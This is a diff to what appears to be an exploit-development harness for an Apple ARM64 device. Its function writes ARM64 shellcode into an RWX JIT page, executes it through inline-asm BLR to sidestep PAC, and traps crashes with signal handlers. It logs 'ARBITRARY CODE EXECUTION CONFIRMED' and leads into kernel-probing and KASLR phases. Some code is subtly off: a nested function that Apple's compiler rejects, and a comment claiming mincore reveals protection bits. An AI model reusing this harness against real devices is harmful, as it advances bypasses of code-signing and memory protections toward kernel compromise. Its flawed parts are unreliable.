@@ -34265,56 +34265,121 @@ void r565_jit_sptm_probe(void) {
     /* Phase 3: Direct RWX code execution */
     rlog("\n--- Phase 3: RWX shellcode execution ---\n");
     if (jit_page != MAP_FAILED) {
-        rlog("  RWX page at %p — writing shellcode directly\n", jit_page);
+        rlog("  RWX page at %p\n", jit_page);
 
-        /* Test 1: Simple return value */
+        /* Check page protection bits via mincore */
+        char mc = 0;
+        mincore(jit_page, 4096, &mc);
+        rlog("  mincore flags: 0x%02x\n", (unsigned char)mc);
+
+        /* Write shellcode: MOV X0, #42; RET */
         uint32_t *code = (uint32_t *)jit_page;
         code[0] = 0xD2800540; /* MOV X0, #42 */
         code[1] = 0xD65F03C0; /* RET */
+        rlog("  Wrote shellcode: [0]=0x%08x [1]=0x%08x\n", code[0], code[1]);
+        rlog("  Readback: [0]=0x%08x [1]=0x%08x\n",
+             *(volatile uint32_t *)jit_page,
+             *(volatile uint32_t *)((char *)jit_page + 4));
 
         sys_icache_invalidate(jit_page, 0x4000);
+        rlog("  icache invalidated\n");
 
-        typedef uint64_t (*fn_t)(void);
-        fn_t fn = (fn_t)jit_page;
-        uint64_t r = fn();
-        rlog("  Shellcode test 1 (MOV X0,#42; RET): returned %llu\n", (unsigned long long)r);
-        if (r == 42) {
-            rlog("  *** ARBITRARY CODE EXECUTION CONFIRMED ***\n\n");
+        /* Try execution via inline asm to bypass PAC issues */
+        rlog("  Attempting execution via BLR...\n");
+        fflush(stdout);
+        if (g_log) fflush(g_log);
+
+        /* Use setjmp/signal to catch crashes */
+        static sigjmp_buf s_jmp;
+        static volatile int s_exec_crashed = 0;
+
+        void exec_crash_handler(int sig) {
+            s_exec_crashed = sig;
+            siglongjmp(s_jmp, 1);
         }
 
-        /* Test 2: Read a register (TPIDR_EL0 — thread pointer) */
-        code[0] = 0xD53BD040; /* MRS X0, TPIDR_EL0 */
+        struct sigaction sa_old_bus, sa_old_segv, sa_old_ill;
+        struct sigaction sa_new;
+        memset(&sa_new, 0, sizeof(sa_new));
+        sa_new.sa_handler = exec_crash_handler;
+        sa_new.sa_flags = 0;
+        sigaction(SIGBUS, &sa_new, &sa_old_bus);
+        sigaction(SIGSEGV, &sa_new, &sa_old_segv);
+        sigaction(SIGILL, &sa_new, &sa_old_ill);
+
+        if (sigsetjmp(s_jmp, 1) == 0) {
+            uint64_t result = 0;
+            __asm__ volatile(
+                "mov x8, %1\n"
+                "blr x8\n"
+                "mov %0, x0\n"
+                : "=r"(result)
+                : "r"(jit_page)
+                : "x0", "x1", "x2", "x3", "x4", "x5", "x6", "x7",
+                  "x8", "x9", "x10", "x30", "memory"
+            );
+            rlog("  *** SHELLCODE RETURNED: %llu ***\n", (unsigned long long)result);
+            if (result == 42) {
+                rlog("  *** ARBITRARY CODE EXECUTION CONFIRMED ***\n");
+            }
+        } else {
+            const char *signame = "UNKNOWN";
+            if (s_exec_crashed == SIGBUS) signame = "SIGBUS";
+            else if (s_exec_crashed == SIGSEGV) signame = "SIGSEGV";
+            else if (s_exec_crashed == SIGILL) signame = "SIGILL";
+            rlog("  Execution CRASHED: %s (%d)\n", signame, s_exec_crashed);
+            rlog("  PAC or W^X enforcement blocked execution\n");
+        }
+
+        sigaction(SIGBUS, &sa_old_bus, NULL);
+        sigaction(SIGSEGV, &sa_old_segv, NULL);
+        sigaction(SIGILL, &sa_old_ill, NULL);
+
+        /* Test: can we mprotect to RX and then exec? */
+        rlog("\n  Testing mprotect(RX) then exec...\n");
+        code[0] = 0xD2800540; /* MOV X0, #42 */
         code[1] = 0xD65F03C0; /* RET */
         sys_icache_invalidate(jit_page, 0x4000);
-        uint64_t tpidr = fn();
-        rlog("  Shellcode test 2 (MRS TPIDR_EL0): 0x%llx\n", (unsigned long long)tpidr);
+        int mp = mprotect(jit_page, 0x4000, PROT_READ | PROT_EXEC);
+        rlog("  mprotect(RX): %s\n", mp == 0 ? "OK" : "FAILED");
 
-        /* Test 3: Read CNTPCT_EL0 (physical timer) */
-        code[0] = 0xD53BE020; /* MRS X0, CNTPCT_EL0 */
-        code[1] = 0xD65F03C0; /* RET */
-        sys_icache_invalidate(jit_page, 0x4000);
-        uint64_t cnt1 = fn();
-        uint64_t cnt2 = fn();
-        rlog("  Shellcode test 3 (CNTPCT_EL0): %llu, delta=%llu\n",
-             (unsigned long long)cnt1, (unsigned long long)(cnt2 - cnt1));
+        if (mp == 0) {
+            s_exec_crashed = 0;
+            sigaction(SIGBUS, &sa_new, &sa_old_bus);
+            sigaction(SIGSEGV, &sa_new, &sa_old_segv);
+            sigaction(SIGILL, &sa_new, &sa_old_ill);
 
-        /* Test 4: Kernel address probe — try reading kernel_task via MRS */
-        rlog("\n--- Phase 4: Kernel probing via shellcode ---\n");
+            if (sigsetjmp(s_jmp, 1) == 0) {
+                uint64_t result = 0;
+                __asm__ volatile(
+                    "mov x8, %1\n"
+                    "blr x8\n"
+                    "mov %0, x0\n"
+                    : "=r"(result)
+                    : "r"(jit_page)
+                    : "x0", "x1", "x2", "x3", "x4", "x5", "x6", "x7",
+                      "x8", "x9", "x10", "x30", "memory"
+                );
+                rlog("  *** RX SHELLCODE RETURNED: %llu ***\n", (unsigned long long)result);
+                if (result == 42) {
+                    rlog("  *** CODE EXECUTION FROM RX PAGE CONFIRMED ***\n");
+                }
+            } else {
+                const char *signame = "UNKNOWN";
+                if (s_exec_crashed == SIGBUS) signame = "SIGBUS";
+                else if (s_exec_crashed == SIGSEGV) signame = "SIGSEGV";
+                else if (s_exec_crashed == SIGILL) signame = "SIGILL";
+                rlog("  RX exec CRASHED: %s (%d)\n", signame, s_exec_crashed);
+            }
 
-        /* Read DAIF (interrupt flags) */
-        code[0] = 0xD53B4200; /* MRS X0, DAIF */
-        code[1] = 0xD65F03C0; /* RET */
-        sys_icache_invalidate(jit_page, 0x4000);
-        uint64_t daif = fn();
-        rlog("  DAIF (interrupt flags): 0x%llx\n", (unsigned long long)daif);
+            sigaction(SIGBUS, &sa_old_bus, NULL);
+            sigaction(SIGSEGV, &sa_old_segv, NULL);
+            sigaction(SIGILL, &sa_old_ill, NULL);
+            /* Restore to RWX for cleanup */
+            mprotect(jit_page, 0x4000, PROT_READ | PROT_WRITE | PROT_EXEC);
+        }
 
-        /* Read CurrentEL */
-        code[0] = 0xD5384240; /* MRS X0, CurrentEL */
-        code[1] = 0xD65F03C0; /* RET */
-        sys_icache_invalidate(jit_page, 0x4000);
-        uint64_t el = fn();
-        rlog("  CurrentEL: 0x%llx (EL%llu)\n", (unsigned long long)el,
-             (unsigned long long)((el >> 2) & 3));
+        rlog("\n--- Phase 4: Kernel probing ---\n");
 
         /* Test 5: Use shellcode + KASLR slide to compute kernel addresses */
         rlog("\n--- Phase 5: KASLR + RWX integration ---\n");
